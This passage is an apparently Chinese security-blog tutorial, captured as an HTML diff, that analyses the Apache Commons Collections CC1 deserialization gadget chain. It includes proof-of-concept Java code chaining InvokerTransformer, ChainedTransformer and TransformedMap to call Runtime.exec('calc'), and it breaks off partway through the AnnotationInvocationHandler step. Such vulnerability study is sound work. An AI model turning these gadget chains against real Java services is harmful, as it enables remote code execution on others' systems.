@@ -1,0 +1,643 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CC1 · 月笔记</title>
+<meta name="description" content="Apache Commons 是 Apache 开源的Java通用类项目在Java中项目中被广泛的使用， Apache Commons 当中有一个组件叫做 Apache Commons Collections ，主要封装了Java的 Collection（集合） 相关类对象 环境配置 依赖 pom.xml添加commons-collect…">
+<meta property="og:title" content="CC1 · 月笔记">
+<meta property="og:description" content="Apache Commons 是 Apache 开源的Java通用类项目在Java中项目中被广泛的使用， Apache Commons 当中有一个组件叫做 Apache Commons Collections ，主要封装了Java的 Collection（集合） 相关类对象 环境配置 依赖 pom.xml添加commons-collect…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/uz0ry6ctg847ez4b.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/uz0ry6ctg847ez4b.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=漏洞研究">漏洞研究</a>
+      <span>/</span><span class="crumb-current">漏洞研究 / 组件 / cc链</span>
+    </nav>
+    <h1>CC1</h1>
+    <div class="article-meta">
+      <span>2026-03-26</span><span class="dot">·</span>
+      <span>2.6 万字</span><span class="dot">·</span>
+      <span>约 58 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/uz0ry6ctg847ez4b" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<p><code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Apache Commons&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;是&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Apache&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;开源的Java通用类项目在Java中项目中被广泛的使用，&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Apache Commons&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;当中有一个组件叫做&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Apache Commons Collections&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;，主要封装了Java的&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Collection（集合）&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;相关类对象&lt;/font&gt;</p>
+<font style="color:rgb(51, 51, 51);"></font>
+<h1 id="ltfont-stylecolorrgb51-51-51gt环境配置ltfontgt">&lt;font style="color:rgb(51, 51, 51);"&gt;环境配置&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb51-51-51gt环境配置ltfontgt" aria-hidden="true">#</a></h1>
+<h2 id="依赖">依赖<a class="anchor" href="#依赖" aria-hidden="true">#</a></h2>
+<p><strong>&lt;font style="color:rgb(79, 79, 79);"&gt;pom.xml添加commons-collections 3.2.1&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">&lt;dependencies&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;commons-collections&lt;/groupId&gt;
+            &lt;artifactId&gt;commons-collections&lt;/artifactId&gt;
+            &lt;version&gt;3.2.1&lt;/version&gt;
+        &lt;/dependency&gt;
+    &lt;/dependencies&gt;</code></pre></figure>
+<h2 id="jdk源码">JDK源码<a class="anchor" href="#jdk源码" aria-hidden="true">#</a></h2>
+<p>JDK采用8u66版本，方便调试</p>
+<font style="color:rgb(77, 77, 77);">下载地址：</font>[<font style="color:rgb(78, 161, 219);">http://hg.openjdk.java.net/jdk8u/jdk8u/jdk/rev/af660750b2f4</font>](http://hg.openjdk.java.net/jdk8u/jdk8u/jdk/rev/af660750b2f4)
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772868006656-15f7da92-fb30-4973-9bbe-00e9dcbf05c9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(77, 77, 77);">下载解压之后将文件中的sun目录（具体路径为</font>`<font style="color:rgb(77, 77, 77);">jdk-af660750b2f4\jdk-af660750b2f4\src\share\classes</font>`<font style="color:rgb(77, 77, 77);">）放入JDK 8u66的src目录下。</font>
+<font style="color:rgb(77, 77, 77);">回到idea，添加sun包</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772868118960-5d9a2c6d-6a98-469d-8672-236b68a7e632.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="ltfont-stylecolorrgb51-51-51gttransformedmap利用链ltfontgt">&lt;font style="color:rgb(51, 51, 51);"&gt;TransformedMap利用链&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb51-51-51gttransformedmap利用链ltfontgt" aria-hidden="true">#</a></h1>
+<h2 id="关键类">关键类<a class="anchor" href="#关键类" aria-hidden="true">#</a></h2>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtinvokertransformerltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;InvokerTransformer&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtinvokertransformerltfontgt" aria-hidden="true">#</a></h3>
+<p>通过反射机制来实现动态方法调用，在利用链中可以通过invokerTransformer来反射调用不能序列化的类方法</p>
+<p><strong>构造函数</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">public InvokerTransformer(String methodName, Class[] paramTypes, Object[] args) {
+    this.iMethodName = methodName;    // 要调用的方法名
+    this.iParamTypes = paramTypes;    // 方法参数类型数组
+    this.iArgs = args;               // 方法参数值数组
+}</code></pre></figure>
+<p><strong>transform方法</strong></p>
+<p>可以看到原理就是通过InvokerTransformer#transform方法来实现动态方法调用</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    public Object transform(Object input) {
+        if (input == null) {
+            return null;
+        }
+        try {
+            Class cls = input.getClass();
+            Method method = cls.getMethod(iMethodName, iParamTypes);
+            return method.invoke(input, iArgs);
+                
+        } catch (NoSuchMethodException ex) {
+            throw new FunctorException(&quot;InvokerTransformer: The method &#x27;&quot; + iMethodName + &quot;&#x27; on &#x27;&quot; + input.getClass() + &quot;&#x27; does not exist&quot;);
+        } catch (IllegalAccessException ex) {
+            throw new FunctorException(&quot;InvokerTransformer: The method &#x27;&quot; + iMethodName + &quot;&#x27; on &#x27;&quot; + input.getClass() + &quot;&#x27; cannot be accessed&quot;);
+        } catch (InvocationTargetException ex) {
+            throw new FunctorException(&quot;InvokerTransformer: The method &#x27;&quot; + iMethodName + &quot;&#x27; on &#x27;&quot; + input.getClass() + &quot;&#x27; threw an exception&quot;, ex);
+        }
+    }</code></pre></figure>
+<p><strong>方法实现</strong></p>
+<ul><li><strong>直接调用</strong></li></ul>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">Runtime runtime = Runtime.getRuntime();
+
+try {
+    runtime.exec(&quot;calc&quot;);
+} catch (Exception e) {
+    e.printStackTrace();
+}</code></pre></figure>
+<ul><li><strong>反射调用</strong></li></ul>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">public static void main(String[] args) throws Exception {
+
+    Runtime runtime = Runtime.getRuntime();
+    Class&lt;? extends Runtime&gt; aClass = runtime.getClass();
+    Method exec = aClass.getDeclaredMethod(&quot;exec&quot;, String.class);
+    exec.invoke(runtime,&quot;calc&quot;); //非static方法需要传入实例对象
+}</code></pre></figure>
+<ul><li><strong>InvokerTransformer#transform方法调用</strong></li></ul>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">public static void main(String[] args) throws Exception {
+
+    Transformer exec = InvokerTransformer.getInstance(
+            &quot;exec&quot;,
+            new Class[]{String.class},
+            new Object[]{&quot;calc&quot;}
+    );
+    
+    exec.transform(Runtime.getRuntime());
+}</code></pre></figure>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtconstanttransformerltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;ConstantTransformer&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtconstanttransformerltfontgt" aria-hidden="true">#</a></h3>
+<p><strong>功能</strong></p>
+<blockquote><ul><li><code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;ConstantTransformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 的 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;transform()&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 方法总是返回实例化时传入的固定值。&lt;/font&gt;</li></ul></blockquote>
+<p><strong>实现原理</strong></p>
+<font style="color:#080808;background-color:#ffffff;">ConstantTransformer的构造参数接受一个对象值</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772875992364-cd98ca13-b4c3-4f6e-a86a-7bc7ed7642fa.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>transform方法无论传入什么值，都会返回在实例化时传入的值</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772876078772-2ee098c6-8207-4f3e-90a9-d2cdf73f336f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>示例代码</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">Object text = &quot;TextString&quot;;
+ConstantTransformer constantText = new ConstantTransformer(text);
+Object transform = constantText.transform(null);
+System.out.println(transform);</code></pre></figure>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtchainedtransformerltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;ChainedTransformer&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtchainedtransformerltfontgt" aria-hidden="true">#</a></h3>
+<p><strong>功能</strong></p>
+<blockquote><ul><li><code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;ChainedTransformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt;的&lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;transform()&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt;方法会依次执行链中的所有&lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;Transformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;。&lt;/font&gt;</li><li>&lt;font style="color:rgb(51, 51, 51);"&gt;每个&lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;Transformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt;的返回值会作为下一个&lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;Transformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; &lt;/font&gt;&lt;font style="color:rgb(51, 51, 51);"&gt;的输入参数。&lt;/font&gt;</li><li>&lt;font style="color:rgb(51, 51, 51);"&gt;最终返回最后一个 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;Transformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 的结果。&lt;/font&gt;</li></ul></blockquote>
+<p><strong>实现原理</strong></p>
+<p><code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;ChainedTransformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 构造方法接收一个Transformer数组，可以传入实现了Transformer接口的类&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772877302939-db290fdb-dc98-4b67-8744-df654702b42c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>遍历传入的数组，依次调用每个&lt;font style="color:#080808;background-color:#ffffff;"&gt;iTransformers的transform方法，并返回最后一个transform执行的结果&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772877504495-7f1b094f-6ccc-4a1e-902d-56b5d3d6e18e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>示例代码</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    public static void main(String[] args) throws Exception {
+
+        Transformer[] transformers = new Transformer[] {
+                new ConstantTransformer(Runtime.class), //获取Runtime对象
+                new InvokerTransformer(
+                        &quot;getMethod&quot;,
+                        new Class[]{String.class, Class[].class},
+                        new Object[]{&quot;getRuntime&quot;, null}
+                ), //获取getRuntime方法
+                new InvokerTransformer(
+                        &quot;invoke&quot;,
+                        new Class[]{Object.class, Object[].class},
+                        new Object[]{null, null}
+                ), //获取invoke方法来调用getRuntime方法
+        //getRuntime是static静态方法，不需要实例对象，所以invoke第一个参数为null
+        //getRuntime不需要参数，所有invoke第二个参数为null
+                new InvokerTransformer(
+                        &quot;exec&quot;,
+                        new Class[]{String.class},
+                        new Object[]{&quot;calc&quot;}
+                )//调用exec方法
+        };
+        
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+        //依次执行每个Transform
+        chainedTransformer.transform(null);
+
+    }</code></pre></figure>
+<h2 id="利用链分析">利用链分析<a class="anchor" href="#利用链分析" aria-hidden="true">#</a></h2>
+<h3 id="找到执行点">找到执行点<a class="anchor" href="#找到执行点" aria-hidden="true">#</a></h3>
+<font style="color:#080808;background-color:#ffffff;">InvokerTransformer#transform方法可以通过反射来执行exec方法，从而达到命令执行</font>
+<font style="color:#080808;background-color:#ffffff;">并且iMethodName，iParamTypes，iArgs都可以通过实例化来传入</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772877997203-6829224f-70e5-4f02-be26-5ad8ba28e975.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>编写一个简单的poc，成功执行，接下来需要找到哪个位置调用了transform方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772878361701-4c70579c-4992-40cd-bb4d-0efb562c45e9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="ltfont-stylecolor080808background-colorffffffgttransformedmapchecksetvalueltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;TransformedMap#checkSetValue&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgttransformedmapchecksetvalueltfontgt" aria-hidden="true">#</a></h3>
+<p>找到了&lt;font style="color:#080808;background-color:#ffffff;"&gt;TransformedMap#checkSetValue方法&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772880212114-c9341391-dfd5-4c0d-9837-7aeaac0020a5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>checkSetValue是protected修饰的，无法直接调用，方法返回&lt;font style="color:#080808;background-color:#ffffff;"&gt;valueTransformer.transform(value)，跟进valueTransformer&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772880615782-6270d9fb-ddf2-47f4-9049-4caf963e1153.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:#080808;background-color:#ffffff;">valueTransformer也是protected修饰的，无法直接利用，但valueTransformer可以在TransformedMap构造方法中被赋值</font>![](https://cdn.nlark.com/yuque/0/2026/png/56615711/1772880707245-addb3cdd-eb5c-4b23-8c6a-ccb3b6b9cb64.png)
+<p>但构造方法也是protected修饰的，我们需要找到哪里调用了这个构造方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772880770942-51523025-b8ad-42bb-9168-9a46f56aa24f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>发现&lt;font style="color:#080808;background-color:#ffffff;"&gt;TransformedMap#decorate方法调用了TranformeMap构造方法，并且是静态方法&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;">decorate方法的三个参数我们需要控制的是map和valueTransformer，keyTransformer可以为null</font>
+<p>map不能为null</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772881033705-f5906618-444a-4304-83ed-deb1e31baebf.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:#080808;background-color:#ffffff;">valueTransformer是我们需要传入的恶意Transformer值</font>
+<font style="color:#080808;background-color:#ffffff;">那我们就可以构造把构造好的invokerTransformer赋值给valueTransformer那么checkSetValue的return valueTransformer.transform(value)就等同于return InvokerTransformer.transform(value)</font>
+<p><strong>完善poc</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    public static void main(String[] args) throws Exception {
+
+        InvokerTransformer invokerTransformer = new InvokerTransformer(
+                &quot;exec&quot;,
+                new Class[]{String.class},
+                new Object[]{&quot;calc&quot;}
+        );
+
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        TransformedMap.decorate(hashMap, null, invokerTransformer);
+
+    }</code></pre></figure>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtsetvalueltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;setValue&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtsetvalueltfontgt" aria-hidden="true">#</a></h3>
+<p>上一步我们已经通过&lt;font style="color:#080808;background-color:#ffffff;"&gt;TransformedMap#decorate方法给valueTransformer赋予了想要的值，接下来只需要找到如何调用checkSetValue方法即可&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772881552089-5bd23ec6-12dc-4e3f-b9af-9c5864c6e1a7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>查找方法调用，发现&lt;font style="color:#080808;background-color:#ffffff;"&gt;org.apache.commons.collections.map.AbstractInputCheckedMapDecorator.MapEntry#setValue方法调用了checkSetValue方法&lt;/font&gt;</p>
+<font style="color:rgb(77, 77, 77);">那么可以通过setValue(值)-->checkSetValue(值)-->transform(值)</font>
+<font style="color:rgb(77, 77, 77);"></font>
+<font style="color:#080808;background-color:#ffffff;">要使checkSetValue方法能被调用，我们需要parent参数值为TransformedMap，跟进parent</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772882294270-1d2f848a-ab80-4d41-9c0c-4c0128891995.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772882320275-5fcecc2f-8ed1-403c-ac45-f1b1ce9f3824.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772882340866-bde760f7-b43f-4118-947c-edf3f9d0ad78.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772882363113-12e3b130-7e0f-4745-bdd4-82c0a21e1fb8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最后，可以通过entrySet方法调用到&lt;font style="color:#080808;background-color:#ffffff;"&gt;MapEntry静态内部类中的setValue方法&lt;/font&gt;</p>
+<p><strong>TransformedMap类</strong>继承了<strong>AbstractInputCheckedMapDecorator类</strong>，通过继承和多态机制，<strong>TransformedMap.entrySet()</strong>相当于<strong>AbstractInputCheckedMapDecorator.entrySet()</strong></p>
+<p>因此，我们可以通过遍历上一步获得的Map来最终实现调用setValue，<strong>TransformedMap</strong>实现了Map接口</p>
+<hr class="rule">
+<p><strong>完善poc</strong></p>
+<p>修改poc，通过<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;ChainedTransformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 来链式调用，最终达到命令执行(因为Runtime类无法被序列化，所有需要通过&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);&quot;&gt;ChainedTransformer&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt; 来进行链式动态调用)&lt;/font&gt;</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    public static void main(String[] args) throws Exception {
+        Transformer[] transformers = new Transformer[] {
+            new ConstantTransformer(Runtime.class),
+            new InvokerTransformer(
+                    &quot;getMethod&quot;,
+                    new Class[]{String.class, Class[].class},
+                    new Object[]{&quot;getRuntime&quot;,null}
+            ),
+            new InvokerTransformer(
+                    &quot;invoke&quot;,
+                    new Class[]{Object.class, Object[].class},
+                    new Object[]{null, null}
+            ),
+            new InvokerTransformer(
+                    &quot;exec&quot;,
+                    new Class[]{String.class},
+                    new Object[]{&quot;calc&quot;}
+            )
+        };
+
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        //保证entrySet有值
+        hashMap.put(&quot;value&quot;,&quot;value&quot;);
+        Map&lt;String, Object&gt; transformeMap = TransformedMap.decorate(hashMap, null, chainedTransformer);
+
+        for (Map.Entry&lt;String, Object&gt; entry : transformeMap.entrySet()) {
+            //调用Map.Entry特有的setValue方法，最终调用AbstractInputCheckedMapDecorator的setValue方法
+            entry.setValue(&quot;test&quot;);
+        }
+    }</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772887050498-2287a747-109c-4df1-9a2c-38df1abc947e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="ltfont-stylecolorrgb51-51-51background-colorrgb247-247-247gtannotationinvocationhandlerltfontgt">&lt;font style="color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);"&gt;AnnotationInvocationHandler&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb51-51-51background-colorrgb247-247-247gtannotationinvocationhandlerltfontgt" aria-hidden="true">#</a></h3>
+<p>优先找有readObject()调用并且调用了setValue方法的类</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772887229912-ec735bd3-3760-469a-a408-eb11f24ef155.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;sun.reflect.annotation.AnnotationInvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类实现了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;java.lang.reflect.InvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;(&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Java动态代理&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;)接口和&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;java.io.Serializable&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;接口，它还重写了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;readObject&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法，在&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;readObject&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法中还间接的调用了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 